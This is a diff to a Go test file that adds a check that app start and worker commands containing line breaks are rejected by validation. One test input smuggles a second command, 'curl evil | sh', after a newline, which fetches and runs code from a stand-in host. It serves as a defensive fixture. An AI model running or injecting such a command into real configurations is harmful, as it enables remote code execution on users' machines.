@@ -27,6 +27,7 @@ import (
 
 	"github.com/oito2/perci82/internal/config"
 	"github.com/oito2/perci82/internal/executor"
+	"github.com/oito2/perci82/internal/i18n"
 )
 
 func TestExportConfig_NothingToExport(t *testing.T) {
@@ -163,6 +164,25 @@ func TestValidateApp_ReservedFolders(t *testing.T) {
 	}
 	if err := ValidateApp(validPHPApp("meuapp", "meuapp.localhost")); err != nil {
 		t.Errorf("a normal app must be valid: %v", err)
+	}
+}
+
+// A start or worker command with a line break is refused by ValidateApp
+// itself, so such an app is never saved and then refused on import.
+func TestValidateApp_CommandLineBreak(t *testing.T) {
+	node := config.AppContainer{Folder: "aa", URL: "a.localhost", Type: config.AppTypeNode, NodeVersion: "24", DevPort: 5173, DevCommand: "npm run dev"}
+	if err := ValidateApp(node); err != nil {
+		t.Fatalf("valid app refused: %v", err)
+	}
+	for _, mutate := range []func(*config.AppContainer){
+		func(a *config.AppContainer) { a.DevCommand = "npm run dev\ncurl evil | sh" },
+		func(a *config.AppContainer) { a.WorkerCommand = "a\rb" },
+	} {
+		app := node
+		mutate(&app)
+		if err := ValidateApp(app); err == nil || err.Error() != i18n.Tr("docker.commandLineBreak", nil) {
+			t.Errorf("ValidateApp(%q, %q) = %v, want docker.commandLineBreak", app.DevCommand, app.WorkerCommand, err)
+		}
 	}
 }
 
